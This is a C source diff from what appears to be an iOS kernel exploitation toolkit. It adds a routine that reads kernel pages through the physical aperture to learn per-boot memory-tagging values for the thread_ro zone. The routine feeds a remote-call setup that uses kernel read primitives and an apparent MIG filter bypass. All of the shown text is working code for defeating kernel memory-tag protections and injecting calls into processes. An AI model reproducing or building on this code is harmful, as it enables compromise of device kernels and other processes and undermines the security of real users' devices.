@@ -4690,11 +4690,72 @@ static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
         (v & 0x00ff000000000000ULL) == 0x00ff000000000000ULL) {
         tag = topByte & 0xfULL;  // stored tagged VA: keep its zone tag
     } else if (topByte != 0xffULL) {
-        tag = 0x5ULL;            // PAC-signed store: thread_ro zone tag (24A446)
+        tag = krw_tro_tag_learned ? krw_tro_tag_learned : 0x5ULL;  // learned below; panic-confirmed default (24A446)
     } else {
         return canon;            // already canonical
     }
     return (canon & ~0x0f00000000000000ULL) | (tag << 56);
+}
+
+// Learn the thread_ro zone tag for this boot/arena instead of
+// trusting the panic-confirmed default (0x5 on 24A446 today): task
+// zone tags demonstrably vary per boot (fe -> f9 across boots), so
+// zone tags are assigned dynamically. Method: PT-walk the dummy
+// tro canonical VA to its PA (krw_va_to_pa_pub), read the page via
+// the physical aperture (krw_aperture_read_pa — no tag check on
+// aperture mappings), and tally tag nibbles of same-page tagged
+// pointers (zone freelist links live in free elements on the page).
+// Best-effort: any failure keeps the default. Sets
+// krw_tro_tag_learned, which rc_/kutils_ tro helpers then prefer.
+static uint32_t rc_learn_tro_tag(uint64_t canonTro)
+{
+    static int tried = 0;
+    if (tried) return krw_tro_tag_learned;
+    tried = 1;
+    if (!canonTro) return 0;
+    uint64_t pageCanon = canonTro & ~0x3fffULL;
+    uint64_t pa = 0;
+    if (!krw_va_to_pa_pub(pageCanon, &pa)) {
+        printf("[RC] tro tag learn: va_to_pa failed for %#llx (keeping default tag 5)\n",
+               (unsigned long long)pageCanon);
+        fflush(stdout);
+        return 0;
+    }
+    uint8_t *buf = (uint8_t *)malloc(0x4000);
+    if (!buf) return 0;
+    if (!krw_aperture_read_pa(pa, buf, 0x4000)) {
+        printf("[RC] tro tag learn: aperture read failed pa=%#llx (keeping default 5)\n",
+               (unsigned long long)pa);
+        fflush(stdout);
+        free(buf);
+        return 0;
+    }
+    int tally[16] = {0};
+    int hits = 0;
+    for (size_t off = 0; off + 8 <= 0x4000; off += 8) {
+        uint64_t v;
+        memcpy(&v, buf + off, 8);
+        if (((v >> 56) & 0xffULL) == 0xffULL) continue;
+        if ((v >> 60) != 0xfULL) continue;
+        if ((v & 0x00ff000000000000ULL) != 0x00ff000000000000ULL) continue;
+        if ((rc_canonical_from_raw44(v) & ~0x3fffULL) != pageCanon) continue;
+        tally[(v >> 56) & 0xfULL]++;
+        hits++;
+    }
+    free(buf);
+    int best = -1, bestN = 0;
+    for (int t = 0; t < 16; t++) {
+        if (tally[t] > bestN) { bestN = tally[t]; best = t; }
+    }
+    printf("[RC] tro tag learn: pa=%#llx hits=%d best=%d count=%d (f1=%d f2=%d f5=%d f7=%d f9=%d fe=%d)\n",
+           (unsigned long long)pa, hits, best, bestN,
+           tally[1], tally[2], tally[5], tally[7], tally[9], tally[0xe]);
+    fflush(stdout);
+    if (best >= 0 && bestN >= 1) {
+        krw_tro_tag_learned = (uint32_t)best;
+        return krw_tro_tag_learned;
+    }
+    return 0;
 }
 
 static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
@@ -5565,7 +5626,9 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // rc_canonical_from_raw44). The hard fail moves below the +/-8
     // discriminator: a wrong configured offset must reach the probe,
     // not bail here.
-    uint64_t dummyThreadTro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + off_thread_t_tro));
+    uint64_t dummyTroRaw = kread64(dummyThreadAddr + off_thread_t_tro);
+    rc_learn_tro_tag(rc_canonical_from_raw44(dummyTroRaw));
+    uint64_t dummyThreadTro = rc_tro_tagged_from_raw(dummyTroRaw);
     bool troOk = is_kaddr_valid(dummyThreadTro);
     if (troOk)
         kread_note_ro_object(rc_canonical_from_raw44(dummyThreadTro));  // seed canonical page; derefs use tagged form
